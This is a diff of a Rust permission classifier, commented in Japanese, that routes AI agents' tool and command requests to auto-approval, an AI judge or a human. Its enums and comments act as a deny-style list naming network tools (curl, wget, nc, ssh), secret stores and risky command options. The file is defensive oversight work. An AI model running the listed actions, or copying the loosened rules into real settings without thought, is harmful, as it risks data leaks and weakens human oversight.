@@ -1,23 +1,22 @@
-//! 確認の 1 段目の判定（判定の表の正本）。どのエージェントも auto で動き、人が決めた許しで通らなかった確認は、まずこの表を通ります。
+//! 確認の 1 段目の判定（判定の表の正本）。人が決めた許しで通らなかった確認は、まずこの表を通ります。
 //!
-//! この表で「明らかに安全」とした物（作業フォルダ・追加フォルダの中の書き換え・読むだけのコマンド・自分の worktree の中の
-//! ビルドとテスト）は、どのエージェントでも聞かずにすぐ通します（`Route::Safe`。速さと費用のため）。それ以外は、push・消す・
-//! 外へ送る・表に無いコマンド・シェルの記号・機微なパス・作業フォルダの外などの危うさの種類（`Risk`）を付けて、2 段目に
-//! 回します（`Route::AskMaster`）。2 段目は、チャンネルのメンバー（とその子）ならチャンネルマスターのエージェントで、
-//! ほかのエージェントは判定役（`judge`）です。人だけに固定する種類はこの表にはありません（`runtime::human_only` が持ちます）。
+//! 表は確認を次の 3 つに分けます（`Route`）。
 //!
-//! 作業フォルダの外: 外に書くのはいつも `Risk::Outside(Write, …)` で判定に回します。外を読むのは、ツールの
-//! 準備が確かめずに通し、外の機微な場所とネットワークの場所だけを `PermissionDetail::ReadOutside` として判定に回します
-//! （どこが機微かは `outside_read_place` が正本で、ツールの準備とこの表が同じ関数を使う）。中か外かは `place` が決めます。
+//! - 安全（`Safe`）: 聞かずに通します。作業フォルダ・追加フォルダ・一時フォルダの中の書き換え、安全なコマンド
+//!   （`command_policy`）、公開ページの取得です。
+//! - 判定（`AskMaster`）: 危うさの種類（`Risk`）を付けて AI に回します。チャンネルのメンバー（とその子）は
+//!   チャンネルマスターが、ほかのエージェントは判定役（`judge`）が答えます。
+//! - 人に聞く（`AskHuman`）: 取り消せない操作です。一覧は `irreversible` が持ちます。
 //!
-//! 判定は `PermissionDetail` と、ツールの準備の段階で分かった型の事実（`Facts`）だけから決め、Provider を知りません。
-//! コマンドは文字列で届くので、ここで語に分けて `KnownCommand`・`RiskyCommand`（enum）に変えます。字を比べるのは
-//! このファイルの中だけで、表（コマンドの語・コマンドごとに許すオプションの一覧 `Spec`・機微なパス）と、それを当てる小さな
-//! 読み取り（`split_words`・`points_outside`・`Spec::allows`）に閉じています。ほかの場所は型だけを見ます。
-//! 安全の表のコマンドは、許すオプションを一覧で持ち、一覧に無いオプションは安全とみなしません（断る一覧にすると、
-//! `rg --hostname-bin` のような知らない抜け道を通してしまうため）。
+//! 作業フォルダの外: 新しく作る物は判定に、書き換えと設定のファイルは人に回します。読む物はツールの準備が確かめずに通し、
+//! 機微な場所とネットワークの場所だけを `PermissionDetail::ReadOutside` として回します（どこが機微かは
+//! `outside_read_place` が正本で、ツールの準備とこの表が同じ関数を使う）。中か外かは `place` が決めます。
+//!
+//! 判定は `PermissionDetail` とツールの準備で分かった型の事実（`Facts`）だけから決め、Provider を知りません。
 //! 判定の流れは `docs/architecture.md` の「チャンネルマスターが確認に答える」にあります。
 
+use crate::command_policy::{Checked, Outcome, Site, site};
+use crate::irreversible::Irreversible;
 use crate::permission::PermissionDetail;
 use std::path::{Component, Path, PathBuf};
 
@@ -28,18 +27,19 @@ pub(crate) enum Route {
     Safe(SafeKind),
     /// 2 段目（チャンネルのメンバーならマスターのエージェント）に、中身と危うさの種類を渡して判断させる。
     AskMaster(Risk),
+    /// 取り消せない操作。人が打った文ではっきり頼んだ物のほかは人に聞く。
+    AskHuman(Irreversible),
 }
 
 /// 明らかに安全な物の種類。
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
 pub(crate) enum SafeKind {
-    /// 作業フォルダ・追加フォルダ（根）の中のファイルの作成・書き換え（根の外へ出る物と機微なパスを除く）。自分の worktree の
-    /// 中に限らない（記録の言葉は `card::SafeClass::Edit`）。
+    /// 作業フォルダ・追加フォルダ・一時フォルダの中のファイルの作成と書き換え（機微なパスを除く）。
     RootEdit,
-    /// 読むだけのコマンド（`git status`・`ls` など）。
-    ReadOnlyCommand(KnownCommand),
-    /// ビルド・テスト・整形・検査（`cargo test`・`make check` など）。リポジトリのコードを動かします。
-    CheckCommand(KnownCommand),
+    /// 安全の表で通ったコマンド（`command_policy`）。
+    Command,
+    /// 公開のサイトとこの Mac の中のページの取得。
+    PublicPage,
 }
 
 /// 決まりの表が付ける危うさの種類。マスターに判断の材料として渡します。
@@ -47,9 +47,6 @@ pub(crate) enum SafeKind {
 pub(crate) enum Risk {
     /// 書き換えとコマンドのほかの操作（子エージェント・MCP・ターミナル・ブラウザ・PR へのコメントなど）。
     Action(ActionKind),
-    /// 確認を出したエージェントに専用の worktree が無いのに、リポジトリのコードを動かすコマンド（ビルド・テスト）を
-    /// 動かす（作業フォルダをマスターや人と共有している）。
-    NoWorktree,
     /// 書く先が分からない（ファイルのツールの準備が書く先を決められなかった）。
     OutsideWorktree,
     /// 根（作業フォルダ・追加フォルダ）の外を読む・書く（`place` が外と決めた先）。外に書くのはいつも、読むのは
@@ -59,6 +56,57 @@ pub(crate) enum Risk {
     SensitivePath(SensitivePath),
     /// 明らかに安全とは言えないコマンド。
     Command(CommandRisk),
+}
+
+/// 判定できなかった確認をどうするか。後ろほど重い。
+#[derive(Clone, Copy, Debug, PartialEq, Eq, PartialOrd, Ord)]
+pub(crate) enum Unjudged {
+    /// 取り消せるので通す。
+    Allow,
+    /// コミットしていない変更やブランチが失われるか、ほかの人に見える。断って理由をエージェントに返す。
+    Refuse,
+    /// 取り消せない操作（`irreversible`）を隠しているかもしれない。人に聞く。
+    AskHuman,
+}
+
+impl Risk {
+    pub(crate) fn unjudged(self, detail: &PermissionDetail) -> Unjudged {
+        match self {
+            Self::Command(risk) => risk.unjudged(),
+            Self::SensitivePath(path) => path.unjudged(),
+            // 新しく作る物と、秘密の無い場所を読む物。
+            Self::Outside(_, OutsidePlace::Plain | OutsidePlace::Network) => Unjudged::Allow,
+            Self::Outside(_, OutsidePlace::Sensitive(_)) | Self::OutsideWorktree => {
+                Unjudged::AskHuman
+            }
+            Self::Action(action) => match action {
+                ActionKind::McpTool => match detail {
+                    PermissionDetail::McpTool { tool, .. }
+                        if crate::irreversible::reads_only(tool) =>
+                    {
+                        Unjudged::Allow
+                    }
+                    _ => Unjudged::AskHuman,
+                },
+                ActionKind::Delegate
+                | ActionKind::Workflow
+                | ActionKind::McpResource
+                | ActionKind::PostComment
+                | ActionKind::Browser
+                | ActionKind::BrowserLeave
+                | ActionKind::WebFetch
+                | ActionKind::Setting => Unjudged::Allow,
+                // 中で何でも動かせるか、判定なしに通すツールを増やす。
+                ActionKind::Skill
+                | ActionKind::McpServer
+                | ActionKind::McpSetup
+                | ActionKind::Terminal
+                | ActionKind::BrowserScript
+                | ActionKind::BrowserUpload
+                | ActionKind::LanguageServer => Unjudged::AskHuman,
+            },
+        }
+    }
 }
 
 /// 根の外のどこか（判定への文で分ける）。
@@ -103,8 +151,7 @@ pub(crate) enum ActionKind {
     Setting,
     /// `allowed-tools` などを持つスキルを使う（そのターンの間、確認なしに通すツールが増える）。
     Skill,
-    /// 内蔵の一覧どおりの MCP サーバーを足す（一覧に無い物・直す・消すは、マスターに聞かず人に回す。
-    /// `McpChange::master_may_answer`）。
+    /// MCP サーバーの設定を足す・直す・消す（秘密の値を渡す物は人に聞く。`McpChange::sends_secret`）。
     McpSetup,
     /// リポジトリが入れたプラグインの言語サーバーを初めて起こす（プラグインのコマンドを動かす）。
     LanguageServer,
@@ -113,24 +160,92 @@ pub(crate) enum ActionKind {
 /// 明らかに安全とは言えないコマンドの、危うさの種類。
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
 pub(crate) enum CommandRisk {
-    /// 表で危ないと分かっているコマンド（push・消す・外へ送るなど）。
+    /// 表で危ないと分かっているコマンド（共有のブランチへの push・外へ送る物など）。
     Known(RiskyCommand),
-    /// `;`・`&&`・`|`・`>`・`$(`・バッククォート・改行・環境変数の前置き・グロブなど、1 つのコマンドとして読めない。
+    /// 部分に分けて読めない書き方か、値の決まらない語がある。
     ShellSyntax,
-    /// どちらの表にも無いコマンド。
+    /// 表に無いコマンド。
     Unknown,
-    /// 安全の表にあるコマンドでも、許すオプションの一覧に無い使い方（`find -delete`・`rg --pre`・`cargo --config` など）。
+    /// 許すオプションの一覧に無い使い方。
     UnsafeOption,
-    /// 作業フォルダの外を指す引数（絶対パス・`~`・`..`）。
+    /// 作業フォルダと一時フォルダの外を指す引数。
     OutsidePathArgument,
-    /// 裏で動かし続ける。
-    Background,
-    /// 安全の表にある名前でも、リポジトリから来たプラグインの `bin/` に同じ名前の物がある（手元に無ければ、そちらが動く。
+    /// 作業フォルダの中の機微なパスを書き換える。
+    SensitivePath(SensitivePath),
+    /// 作業フォルダか一時フォルダの全部を消す。
+    WholeFolder,
+    /// コマンドの動き方か探す場所を変える環境変数（`PATH`・`GIT_*` など）を決める。
+    Environment,
+    /// 引数か、同じ文の中で書いたファイルのプログラムが、画面に出すだけとは言えない。
+    InlineCode,
+    /// 同じく、計算と今のフォルダの下のファイルの読み書きだけに見える。
+    LocalCode,
+    /// 環境変数を全部出す（鍵が入っていることが多い）。
+    AllVariables,
+    /// 外から取った物を動かす。
+    Downloaded,
+    /// 安全の表にある名前でも、リポジトリから来たプラグインの `bin/` に同じ名前の物がある（ほかに無ければそちらが動く。
     /// `delegation_facts::from_repository_bin` が見る）。
     RepositoryProgram,
-    /// 読むだけの git のコマンドでも、作業フォルダの直下に git のディレクトリ（`.git`）が無い。git は作業フォルダの中の
-    /// ファイルを設定として読むことがあり、設定に書かれたコマンドが動く（`Facts::git_dir`）。
+    /// git を動かすフォルダに git のディレクトリ（`.git`）が無い。git は作業フォルダの中のファイルを設定として読むことがあり、
+    /// 設定に書かれたコマンドが動く。
     NoGitDir,
+}
+
+impl CommandRisk {
+    pub(crate) fn unjudged(self) -> Unjudged {
+        match self {
+            Self::Known(command) => command.unjudged(),
+            Self::SensitivePath(path) => path.unjudged(),
+            // 動かすプログラムの場所や設定を変えるだけの物は、リポジトリのスクリプトと同じに扱う。
+            Self::Unknown | Self::LocalCode | Self::Environment => Unjudged::Allow,
+            Self::WholeFolder => Unjudged::Refuse,
+            Self::ShellSyntax
+            | Self::UnsafeOption
+            | Self::OutsidePathArgument
+            | Self::InlineCode
+            | Self::AllVariables
+            | Self::Downloaded
+            | Self::RepositoryProgram
+            | Self::NoGitDir => Unjudged::AskHuman,
+        }
+    }
+}
+
+impl RiskyCommand {
+    fn unjudged(self) -> Unjudged {
+        match self {
+            Self::Install | Self::GitHub => Unjudged::Allow,
+            // 共有のブランチへの push・作業中の変更を捨てる物・ブランチと worktree の削除。
+            Self::GitPush
+            | Self::GitRewrite
+            | Self::Remove
+            | Self::DeleteBranch(_)
+            | Self::RemoveWorktree(_)
+            | Self::RemoveWorktreeFolder(_) => Unjudged::Refuse,
+            Self::Network | Self::Privilege => Unjudged::AskHuman,
+        }
+    }
+}
+
+impl SensitivePath {
+    /// ほかのコマンドの動きを変える物は通さない。
+    fn unjudged(self) -> Unjudged {
+        match self {
+            Self::Secrets | Self::AgentConfig | Self::CiConfig | Self::BuildDefinition => {
+                Unjudged::Allow
+            }
+            _ => Unjudged::AskHuman,
+        }
+    }
+
+    /// 鍵やパスワードが入っている場所か（読むだけでも人に聞く）。
+    pub(crate) fn holds_secrets(self) -> bool {
+        matches!(
+            self,
+            Self::Secrets | Self::Keychains | Self::BrowserData | Self::ShellHistory
+        )
+    }
 }
 
 /// 表で危ないと分かっているコマンド。
@@ -138,16 +253,14 @@ pub(crate) enum CommandRisk {
 pub(crate) enum RiskyCommand {
     /// `git push`（外へ送る。取り消しにくい）。
     GitPush,
-    /// `git commit`（手元の履歴に残す）。
-    GitCommit,
     /// git の履歴・ブランチ・作業中の変更・設定を変えるか捨てる（`reset`・`clean`・`branch`・`checkout`・`stash` など）。
     GitRewrite,
     /// ファイルを消す（`rm`・`rmdir`・`trash`・`unlink`）。
     Remove,
     /// 外とやり取りする（`curl`・`wget`・`ssh`・`scp`・`rsync`・`nc`・`gh`）。
     Network,
-    /// パッケージを公開する（`npm publish`・`cargo publish`）。
-    Publish,
+    /// GitHub の PR と issue を作るか直す（後から直せる）。
+    GitHub,
     /// パッケージを取ってきて入れる・動かす（`npm install`・`cargo install`・`npx` など）。
     Install,
     /// 権限を上げる（`sudo` など）。
@@ -203,61 +316,21 @@ pub(crate) enum SensitivePath {
     HomeRoot,
 }
 
-/// 安全の表にあるコマンド。
-#[derive(Clone, Copy, Debug, PartialEq, Eq)]
-pub(crate) enum KnownCommand {
-    GitStatus,
-    GitDiff,
-    GitLog,
-    GitShow,
-    Ls,
-    Cat,
-    Head,
-    Tail,
-    Wc,
-    /// 行を番号で選んで出すだけの `sed -n '1,200p'`。
-    SedPrint,
-    Nl,
-    Pwd,
-    Rg,
-    Grep,
-    Find,
-    CargoBuild,
-    CargoCheck,
-    CargoTest,
-    CargoClippy,
-    CargoFmt,
-    MakeCheck,
-    MakeTest,
-    NpmTest,
-    NpmRunBuild,
-    NpmRunLint,
-    NpmRunTest,
-}
-
-/// 安全の表のコマンドの種類。
-#[derive(Clone, Copy, Debug, PartialEq, Eq)]
-enum CommandClass {
-    ReadOnly,
-    Check,
-}
-
 /// 判定に使う、ツールの準備の段階で分かった型の事実。分からない物は `None` や偽にし、安全とはみなしません。
 #[derive(Clone, Debug, Default, PartialEq, Eq)]
 pub(crate) struct Facts {
-    /// 確認を出したエージェント自身の、専用の worktree（無ければ `None`）。worktree・ブランチを消すコマンドが、
-    /// 自身の物か・ほかの物かを見分けるのにも使う。「worktree があるか」と「その名前」を 1 つの欄で持ち、食い違う組を作れないようにする。
-    pub worktree: Option<OwnWorktree>,
     /// ファイルのツールなら、読む・書く先（根の中か外か。`place` が決めた物）。
     pub file: Option<FileTarget>,
-    /// コマンドなら、引数のパスをシンボリックリンクまで解いて、作業フォルダの外を指すものがあるか。
-    /// 分からない（`None`）ときは、安全なコマンドでも安全とみなさない。
-    pub args: Option<ArgPaths>,
-    /// 作業フォルダの直下に、git が必ず先に読むディレクトリ（`.git`）があるか（`delegation_facts::has_git_dir`）。
-    /// 無いか分からなければ偽で、git のコマンドを安全とみなさない。
+    /// 根の外の先が一時フォルダの中か。
+    pub temporary: bool,
+    /// コマンドを部分に分けて調べた結果（`command_policy::check`）。
+    pub command: Option<Checked>,
+    /// ターミナルに打つ文にある取り消せない操作。
+    pub typed: Option<Irreversible>,
+    /// 根の直下に git が必ず先に読むディレクトリ（`.git`）があるか（`delegation_facts::has_git_dir`）。
     pub git_dir: bool,
-    /// ホームフォルダ（シンボリックリンクを解いたもの）。ホームの下の機微な場所（`~/.ssh`・シェルの設定など）を、
-    /// 根がどこでも見分けるのに使う。分からない（`None`）ときは、ファイルの書き換えを安全とみなさない。
+    /// ホームフォルダ（シンボリックリンクを解いたもの）。ホームの下の機微な場所（`~/.ssh`・シェルの設定など）を見分けるのに
+    /// 使う。分からない（`None`）ときはファイルの書き換えを安全とみなさない。
     pub home: Option<PathBuf>,
 }
 
@@ -278,23 +351,6 @@ impl OwnWorktree {
             .join(crate::worktree::WORKTREES_DIR)
             .join(&self.name)
     }
-}
-
-/// コマンドの引数のパスが、作業フォルダの中に収まるか（`delegation_facts` がファイルシステムを見て作る）。
-#[derive(Clone, Copy, Debug, PartialEq, Eq)]
-pub(crate) enum ArgPaths {
-    /// どの引数も、作業フォルダの中を指すか、パスとして当たる物が無い。
-    Inside,
-    /// シンボリックリンクを解くと、作業フォルダの外を指す引数がある。
-    Outside,
-}
-
-/// コマンドを語に分けます（引用符を解いたもの）。シェルの記号や環境変数の前置きがあって 1 つのコマンドとして
-/// 読めなければ `None`。引数のパスを確かめる側（`delegation_facts`）が使います。
-pub(crate) fn command_words(command: &str) -> Option<Vec<String>> {
-    split_words(command)
-        .ok()
-        .filter(|words| !words.first().is_some_and(|word| word.contains('=')))
 }
 
 /// ファイルのツールの読む・書く先（`place::existing`・`place::for_write` が決める。ほかで決め直さない）。
@@ -337,11 +393,15 @@ pub(crate) enum FileRoot {
 /// 確認を誰が答えるかを決めます。
 pub(crate) fn classify(detail: &PermissionDetail, facts: &Facts) -> Route {
     let ask = |action| Route::AskMaster(Risk::Action(action));
+    if let Some(kind) = crate::irreversible::of_detail(detail) {
+        return Route::AskHuman(kind);
+    }
     // ワイルドカードを使わない。種類が増えたら、ここに判定を書くまでビルドが通らない。
     match detail {
-        PermissionDetail::Write { .. } | PermissionDetail::Edit { .. } => classify_file(facts),
-        // 外を読む確認は、機微な場所かネットワークの場所のときだけ出る（ふつうの外は、ツールの準備が確認なしに通す）。
-        // どこかは、ツールの準備と同じ関数（`outside_read_place`）で決め直す（事実が無ければ、ふつうの外として判定に回す）。
+        PermissionDetail::Write { overwrites, .. } => classify_file(facts, *overwrites),
+        PermissionDetail::Edit { .. } => classify_file(facts, true),
+        // 外を読む確認は、機微な場所かネットワークの場所のときだけ出る（普通の外はツールの準備が確認なしに通す）。
+        // どこかは、ツールの準備と同じ関数（`outside_read_place`）で決め直す（事実が無ければ普通の外として判定に回す）。
         PermissionDetail::ReadOutside { tool, .. } => {
             let place = match &facts.file {
                 Some(FileTarget::Outside(outside)) => {
@@ -349,48 +409,36 @@ pub(crate) fn classify(detail: &PermissionDetail, facts: &Facts) -> Route {
                 }
                 Some(FileTarget::Root(_)) | None => None,
             };
-            Route::AskMaster(Risk::Outside(
-                crate::outside_reads::Access::Read,
-                place.unwrap_or(OutsidePlace::Plain),
-            ))
-        }
-        PermissionDetail::Command {
-            command,
-            background,
-            ..
-        } => {
-            if *background {
-                return Route::AskMaster(Risk::Command(CommandRisk::Background));
-            }
-            match classify_command(command, facts.worktree.as_ref()) {
-                // 字の上では安全でも、引数のパスを解くと外を指す（か、確かめられていない）なら安全とみなさない。
-                Route::Safe(_) if facts.args != Some(ArgPaths::Inside) => {
-                    Route::AskMaster(Risk::Command(CommandRisk::OutsidePathArgument))
+            match place.unwrap_or(OutsidePlace::Plain) {
+                OutsidePlace::Sensitive(kind) if kind.holds_secrets() => {
+                    Route::AskHuman(Irreversible::ReadSecret)
                 }
-                // ビルド・テストはリポジトリのコードを動かすので、自分の worktree の中だけ通す（作業フォルダをマスターや
-                // 人と共有しているなら、2 段目に回す）。読むだけのコマンドは worktree の有無を問わない。
-                Route::Safe(SafeKind::CheckCommand(_)) if facts.worktree.is_none() => {
-                    Route::AskMaster(Risk::NoWorktree)
-                }
-                // つないだコマンドは、どれか 1 つでも git なら当てる。
-                Route::Safe(_) if !facts.git_dir && runs_git(command) => {
-                    Route::AskMaster(Risk::Command(CommandRisk::NoGitDir))
-                }
-                route => route,
+                place => Route::AskMaster(Risk::Outside(crate::outside_reads::Access::Read, place)),
             }
         }
+        PermissionDetail::Command { .. } => match facts.command.as_ref().map(|it| it.outcome) {
+            Some(Outcome::Safe) => Route::Safe(SafeKind::Command),
+            Some(Outcome::Judge(risk)) => Route::AskMaster(Risk::Command(risk)),
+            Some(Outcome::Human(kind)) => Route::AskHuman(kind),
+            None => Route::AskMaster(Risk::Command(CommandRisk::ShellSyntax)),
+        },
+        PermissionDetail::Terminal { .. } => facts
+            .typed
+            .map_or(ask(ActionKind::Terminal), Route::AskHuman),
+        PermissionDetail::WebFetch { url, .. } => match site(url) {
+            Site::Local | Site::Public => Route::Safe(SafeKind::PublicPage),
+            Site::Unclear => ask(ActionKind::WebFetch),
+        },
         PermissionDetail::Delegate { .. } => ask(ActionKind::Delegate),
         PermissionDetail::Workflow { .. } => ask(ActionKind::Workflow),
         PermissionDetail::McpServer { .. } => ask(ActionKind::McpServer),
         PermissionDetail::McpTool { .. } => ask(ActionKind::McpTool),
         PermissionDetail::McpResource { .. } => ask(ActionKind::McpResource),
-        PermissionDetail::Terminal { .. } => ask(ActionKind::Terminal),
         PermissionDetail::PostComment { .. } => ask(ActionKind::PostComment),
         PermissionDetail::Browser { .. } => ask(ActionKind::Browser),
         PermissionDetail::BrowserScript { .. } => ask(ActionKind::BrowserScript),
         PermissionDetail::BrowserUpload { .. } => ask(ActionKind::BrowserUpload),
         PermissionDetail::BrowserLeave { .. } => ask(ActionKind::BrowserLeave),
-        PermissionDetail::WebFetch { .. } => ask(ActionKind::WebFetch),
         PermissionDetail::Setting { .. } => ask(ActionKind::Setting),
         PermissionDetail::Skill { .. } => ask(ActionKind::Skill),
         PermissionDetail::McpSetup { .. } => ask(ActionKind::McpSetup),
@@ -410,34 +458,52 @@ pub(crate) fn unless_repository_program(route: Route, repository_program: bool) 
     }
 }
 
-/// ファイルの書き換え。作業フォルダか追加フォルダ（`FileRoot` のどちらでも）の中で、根の外へ出ず、機微なパスでなければ
-/// 安全（自分の worktree の中に限らない。Claude Code の auto の「作業フォルダの中の編集は通す」と同じ）。
-///
-/// 根の外に書くのは、いつも判定に回す（外は利用者が見ていない所なので。人の「常に許可」や
-/// 「このセッションでは聞かない」でも通さない。`PermissionEngine::decide` も外の書き換えを通さない）。
-fn classify_file(facts: &Facts) -> Route {
+/// ファイルの書き換え。作業フォルダ・追加フォルダ・一時フォルダの中で、機微なパスでなければ安全（ビルドの定義は
+/// 普段の開発で直すので安全とする）。根の外は、新しく作る物を判定に、書き換えと設定のファイルを人に回す。
+fn classify_file(facts: &Facts, overwrites: bool) -> Route {
+    let home = facts.home.as_deref();
     let file = match &facts.file {
         Some(FileTarget::Root(file)) => file,
         Some(FileTarget::Outside(outside)) => {
-            return Route::AskMaster(Risk::Outside(
-                crate::outside_reads::Access::Write,
-                outside_write_place(outside, facts.home.as_deref()),
-            ));
+            let git = sensitive_path(&outside.path) == Some(SensitivePath::GitDir);
+            return if facts.temporary && !git {
+                Route::Safe(SafeKind::RootEdit)
+            } else if !facts.temporary && (overwrites || changes_settings(outside, home)) {
+                Route::AskHuman(Irreversible::OutsideChange)
+            } else {
+                Route::AskMaster(Risk::Outside(
+                    crate::outside_reads::Access::Write,
+                    outside_write_place(outside, home),
+                ))
+            };
         }
         None => return Route::AskMaster(Risk::OutsideWorktree),
     };
     if leaves_root(&file.relative) {
         return Route::AskMaster(Risk::OutsideWorktree);
     }
-    match sensitive_target(file, facts.home.as_deref(), facts.git_dir) {
+    match sensitive_target(file, home, facts.git_dir) {
+        Some(SensitivePath::BuildDefinition) | None => Route::Safe(SafeKind::RootEdit),
         Some(kind) => Route::AskMaster(Risk::SensitivePath(kind)),
-        None => Route::Safe(SafeKind::RootEdit),
     }
+}
+
+/// 根の外の先が、新しく作るだけでもほかの物の動きを変える場所（シェルの設定・ログインのたびに動く物など）か。
+pub(crate) fn changes_settings(outside: &OutsideFacts, home: Option<&Path>) -> bool {
+    matches!(
+        outside_write_place(outside, home),
+        OutsidePlace::Sensitive(kind)
+            if !matches!(kind, SensitivePath::BuildDefinition | SensitivePath::CiConfig)
+    )
 }
 
 /// 書く先が機微な場所か。根からの相対パスだけでなく、根そのもの（絶対パス）とホームフォルダからの位置も見る
 /// （根が `~/.ssh` やホームフォルダそのものなら、根からの相対パスはふつうの名前に見えるため）。
-fn sensitive_target(file: &FileFacts, home: Option<&Path>, git_dir: bool) -> Option<SensitivePath> {
+pub(crate) fn sensitive_target(
+    file: &FileFacts,
+    home: Option<&Path>,
+    git_dir: bool,
+) -> Option<SensitivePath> {
     if let Some(kind) = sensitive_path(&file.relative) {
         return Some(kind);
     }
@@ -760,7 +826,7 @@ fn leaves_root(path: &Path) -> bool {
 }
 
 /// worktree の中でも危ないパスの表。macOS のファイルシステムは大文字と小文字を区別しないことが多いので、小文字にして比べる。
-fn sensitive_path(relative: &Path) -> Option<SensitivePath> {
+pub(crate) fn sensitive_path(relative: &Path) -> Option<SensitivePath> {
     let parts = lowercase_parts(relative);
     let name = parts.last()?.as_str();
     let folders = &parts[..parts.len() - 1];
@@ -867,781 +933,14 @@ fn sensitive_path(relative: &Path) -> Option<SensitivePath> {
     None
 }
 
-/// 安全の表（先頭の語の並び）。語を比べるのは、コマンドの表と `sensitive_path` の中だけ。
-const COMMANDS: &[(&[&str], KnownCommand)] = &[
-    (&["git", "status"], KnownCommand::GitStatus),
-    (&["git", "diff"], KnownCommand::GitDiff),
-    (&["git", "log"], KnownCommand::GitLog),
-    (&["git", "show"], KnownCommand::GitShow),
-    (&["ls"], KnownCommand::Ls),
-    (&["cat"], KnownCommand::Cat),
-    (&["head"], KnownCommand::Head),
-    (&["tail"], KnownCommand::Tail),
-    (&["wc"], KnownCommand::Wc),
-    (&["sed", "-n"], KnownCommand::SedPrint),
-    (&["nl"], KnownCommand::Nl),
-    (&["pwd"], KnownCommand::Pwd),
-    (&["rg"], KnownCommand::Rg),
-    (&["grep"], KnownCommand::Grep),
-    (&["find"], KnownCommand::Find),
-    (&["cargo", "build"], KnownCommand::CargoBuild),
-    (&["cargo", "check"], KnownCommand::CargoCheck),
-    (&["cargo", "test"], KnownCommand::CargoTest),
-    (&["cargo", "clippy"], KnownCommand::CargoClippy),
-    (&["cargo", "fmt"], KnownCommand::CargoFmt),
-    (&["make", "check"], KnownCommand::MakeCheck),
-    (&["make", "test"], KnownCommand::MakeTest),
-    (&["npm", "test"], KnownCommand::NpmTest),
-    (&["npm", "run", "build"], KnownCommand::NpmRunBuild),
-    (&["npm", "run", "lint"], KnownCommand::NpmRunLint),
-    (&["npm", "run", "test"], KnownCommand::NpmRunTest),
-];
-
-impl KnownCommand {
-    fn class(self) -> CommandClass {
-        match self {
-            Self::GitStatus
-            | Self::GitDiff
-            | Self::GitLog
-            | Self::GitShow
-            | Self::Ls
-            | Self::Cat
-            | Self::Head
-            | Self::Tail
-            | Self::Wc
-            | Self::SedPrint
-            | Self::Nl
-            | Self::Pwd
-            | Self::Rg
-            | Self::Grep
-            | Self::Find => CommandClass::ReadOnly,
-            Self::CargoBuild
-            | Self::CargoCheck
-            | Self::CargoTest
-            | Self::CargoClippy
-            | Self::CargoFmt
-            | Self::MakeCheck
-            | Self::MakeTest
-            | Self::NpmTest
-            | Self::NpmRunBuild
-            | Self::NpmRunLint
-            | Self::NpmRunTest => CommandClass::Check,
-        }
-    }
-
-    /// このコマンドで許すオプションの一覧。
-    fn spec(self) -> &'static Spec {
-        match self {
-            Self::GitStatus => &GIT_STATUS,
-            Self::GitDiff => &GIT_DIFF,
-            Self::GitLog => &GIT_LOG,
-            Self::GitShow => &GIT_SHOW,
-            Self::Ls => &LS,
-            Self::Cat => &CAT,
-            Self::Head => &HEAD,
-            Self::Tail => &TAIL,
-            Self::Wc => &WC,
-            Self::SedPrint => &SED_FILES,
-            Self::Nl => &NL,
-            Self::Pwd => &NO_ARGS,
-            Self::Rg => &RG,
-            Self::Grep => &GREP,
-            Self::Find => &FIND,
-            Self::CargoBuild | Self::CargoCheck => &CARGO_BUILD,
-            Self::CargoTest => &CARGO_TEST,
-            Self::CargoClippy => &CARGO_CLIPPY,
-            Self::CargoFmt => &CARGO_FMT,
-            // 変数の上書き（`CC=…`）やファイルの指定で中身を変えられるので、引数は取らない。
-            Self::MakeCheck | Self::MakeTest => &NO_ARGS,
-            // `--script-shell` などで中身を変えられるので、引数は取らない。
-            Self::NpmTest | Self::NpmRunBuild | Self::NpmRunLint | Self::NpmRunTest => &NO_ARGS,
-        }
-    }
-
-    /// 引数を [`Spec::operands`] で読みます。`sed -n` は、先に式が行の番号で選んで出すだけの物かを見ます（式には、
-    /// ファイルに書く `w` やコマンドを動かす `e` も書けるため）。
-    fn operands(self, args: &[String]) -> Option<Vec<&str>> {
-        match self {
-            Self::SedPrint => {
-                let (script, files) = args.split_first()?;
-                prints_lines(script).then(|| self.spec().operands(files))?
-            }
-            _ => self.spec().operands(args),
-        }
-    }
-}
-
-/// `sed` の式が、行の番号で選んで出すだけ（`5p`・`1,200p`・`10,$p`）か。
-fn prints_lines(script: &str) -> bool {
-    let Some(lines) = script.strip_suffix('p') else {
-        return false;
-    };
-    let number =
-        |text: &str| text == "$" || (!text.is_empty() && text.chars().all(|c| c.is_ascii_digit()));
-    match lines.split_once(',') {
-        Some((from, to)) => number(from) && number(to),
-        None => number(lines),
-    }
-}
-
-/// コマンドごとに許すオプションの一覧。ここに無いオプションは安全とみなしません（断る一覧にしない）。
-struct Spec {
-    /// 値を取らない短いオプションの字（`-la` のように並べてよい）。
-    short: &'static str,
-    /// 値を取る短いオプションの字（`-n 5`・`-n5`）。
-    short_valued: &'static str,
-    /// 値を省ける短いオプションの字（`-U`・`-U5`）。値はくっついた形だけで、次の引数を値として読まない。
-    short_optional: &'static str,
-    /// 値を取らない、語のオプション（`--oneline`・find の `-print`）。`=値` を付けた形は許さない。
-    long: &'static [&'static str],
-    /// 値を必ず取る、語のオプション（`--max-count 5`・`--max-count=5`・find の `-name x`）。値を省ける物は入れない。
-    long_valued: &'static [&'static str],
-    /// 値を省ける、語のオプション（`--pretty`・`--pretty=oneline`）。次の引数を値として読まない。
-    long_optional: &'static [&'static str],
-    /// オプションでない引数（パス・パターン・テストの名前）を取るか。
-    positional: bool,
-    /// `--` のあとの引数の扱い。
-    after_dashes: AfterDashes,
-}
-
-/// `--` のあとの引数の扱い。
-enum AfterDashes {
-    /// `--` を許さない。
-    Refuse,
-    /// オプションでない引数として読む（`positional` のときだけ許す）。
-    Positional,
-    /// 別の一覧で読む（`cargo test --` のテストの引数など）。
-    Spec(&'static Spec),
-}
-
-impl Spec {
-    /// 引数をこの一覧で読み、パスかもしれない語（オプションでない引数・`--` のあとの語・オプションの値。値は
-    /// くっついた形も含む）を返します。一覧で許さない使い方なら `None`。
-    ///
-    /// どの値がパスかはオプションごとに違うので、値はすべてパスの候補にします（確かめすぎる側に倒す）。
-    /// 次の引数を値として読むときは、その語が `-` で始まれば断る（どのコマンドにも共通）。実物のコマンドが値を省ける
-    /// オプションを、一覧が「次の語は値」と読み違えると、次のオプション（`--output=…` など）を見落とすため。
-    fn operands<'a>(&self, args: &'a [String]) -> Option<Vec<&'a str>> {
